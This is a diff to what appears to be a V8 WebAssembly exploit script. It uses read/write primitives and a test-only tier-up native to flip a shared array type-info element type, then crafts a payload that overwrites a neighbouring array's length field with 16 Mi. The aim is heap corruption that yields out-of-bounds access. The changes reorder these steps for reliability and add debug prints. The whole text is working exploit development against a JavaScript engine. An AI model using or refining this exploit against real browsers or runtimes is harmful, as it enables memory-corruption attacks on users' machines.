@@ -97,18 +97,19 @@ while (span < 400 && r8(oA + header + span) === 0x11) span++;
 print('CONTROL untouched=' + (r32(oB) === mapB &&
       r32(oB + lenField) === LEN_B) + ' measuredSpan=' + span + ' n=' + n);
 
-%WasmTierUpFunction(x.copy_u8);
-print('CONTROL top-tier requested for copy_u8');
-
-// Flip only the shared i8 WasmTypeInfo element type; the Map stride stays 1.
+// Read the externref encoding and craft the source payload while the array is
+// still an ordinary i8 array; tier-up and the TypeInfo flip happen afterwards so
+// no recompilation or allocation can interleave with the corrupted window.
 const refTi = r32(r32(oR) + 0x14);
 const refElem = r32(refTi + 0x8);
 const ti = r32(mapA + 0x14);
 const oldElem = r32(ti + 0x8);
+print('S1 refElem=' + refElem + ' oldElem=' + oldElem + ' ti=' + ti);
 
 const kHuge = 0x01000000;            // 16 Mi elements
 const hugeLen = kHuge;               // length field is a raw int32
 for (let i = 0; i < target + 16; i++) x.set_u8(src, i, 0);
+print('S2 zeroed');
 function put32(at, v) {
   for (let i = 0; i < 4; i++) x.set_u8(src, at + i, (v >>> (8 * i)) & 0xff);
 }
@@ -116,7 +117,10 @@ put32(target, mapB);                 // keep B's Map pointer; all other copied
                                      // slots stay Smi0 so the range write
                                      // barrier only ever sees valid pointers
 put32(target + lenField, hugeLen);   // enlarge only the length
-print('CORRUPT elem ' + oldElem + ' -> ' + refElem + ' stride still 1');
+print('S3 crafted target=' + target + ' mapB=' + mapB + ' huge=' + hugeLen);
+
+%WasmTierUpFunction(x.copy_u8);
+print('S4 top-tier requested for copy_u8');
 w32(ti + 0x8, refElem);
 
 print('TRIGGER reference-slot array.copy length=' + n);
